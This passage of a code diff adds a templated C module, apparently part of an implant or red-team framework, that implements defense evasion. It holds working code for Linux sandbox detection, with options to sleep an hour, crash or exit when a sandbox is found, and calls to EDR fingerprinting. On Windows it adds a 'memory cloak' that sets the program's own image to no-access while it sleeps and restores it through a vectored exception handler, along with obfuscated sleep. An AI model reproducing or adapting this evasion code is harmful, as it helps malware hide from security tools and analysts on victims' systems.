+    extern void mod_evasion_memory_cloak_init(void);
+    mod_evasion_memory_cloak_init();
+{% endif %}
+
+#else
+
+{% if mod.adaptive | default(false) %}
+    fingerprint_edr_linux();
+{% endif %}
+
+{% if "sandbox_detect" in mod.techniques or mod.techniques is not defined %}
+    if (detect_sandbox_linux()) {
+{% if mod.sandbox_action == "sleep_long" %}
+        sleep(3600);
+{% elif mod.sandbox_action == "crash" %}
+        *((int *)0) = 0;
+{% else %}
+        _exit(0);
+{% endif %}
+    }
+{% endif %}
+
+#endif
+
+    initialized = 1;
+    return 0;
+}
+
+{% if "memory_cloak" in mod.techniques %}
+#ifdef _WIN32
+static PVOID _mc_veh_handle = NULL;
+static PVOID _mc_payload_base = NULL;
+static SIZE_T _mc_payload_size = 0;
+
+static LONG CALLBACK _mc_veh_handler(PEXCEPTION_POINTERS ep) {
+    if (ep->ExceptionRecord->ExceptionCode == EXCEPTION_ACCESS_VIOLATION &&
+        _mc_payload_base && _mc_payload_size) {
+        ULONG_PTR fault_addr = ep->ExceptionRecord->ExceptionInformation[1];
+        ULONG_PTR base = (ULONG_PTR)_mc_payload_base;
+        if (fault_addr >= base && fault_addr < base + _mc_payload_size) {
+            DWORD old;
+            VirtualProtect(_mc_payload_base, _mc_payload_size, PAGE_EXECUTE_READ, &old);
+            return EXCEPTION_CONTINUE_EXECUTION;
+        }
+    }
+    return EXCEPTION_CONTINUE_SEARCH;
+}
+
+void mod_evasion_memory_cloak_init(void) {
+    HMODULE hMod = GetModuleHandle(NULL);
+    if (!hMod) return;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)hMod;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return;
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)((BYTE *)hMod + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return;
+    _mc_payload_base = (PVOID)hMod;
+    _mc_payload_size = nt->OptionalHeader.SizeOfImage;
+    _mc_veh_handle = AddVectoredExceptionHandler(1, _mc_veh_handler);
+}
+
+void mod_evasion_memory_cloak_sleep(void) {
+    if (!_mc_payload_base || !_mc_payload_size) return;
+    DWORD old;
+    VirtualProtect(_mc_payload_base, _mc_payload_size, PAGE_NOACCESS, &old);
+}
+
+void mod_evasion_memory_cloak_wake(void) {
+    if (!_mc_payload_base || !_mc_payload_size) return;
+    DWORD old;
+    VirtualProtect(_mc_payload_base, _mc_payload_size, PAGE_EXECUTE_READ, &old);
+}
+#endif
+{% endif %}
+
+{% if "sleep_obf" in mod.techniques or mod.techniques is not defined %}
+#ifdef _WIN32
+void mod_evasion_sleep(DWORD ms) {
+{% if "memory_cloak" in mod.techniques %}
+    mod_evasion_memory_cloak_sleep();
+{% endif %}
+    sleep_obfuscated(ms);
+{% if "memory_cloak" in mod.techniques %}
+    mod_evasion_memory_cloak_wake();
+{% endif %}
+}
+#else
+void mod_evasion_sleep_linux(unsigned int ms) {
+    sleep_obfuscated_linux(ms);
+}
+#endif
+{% endif %}
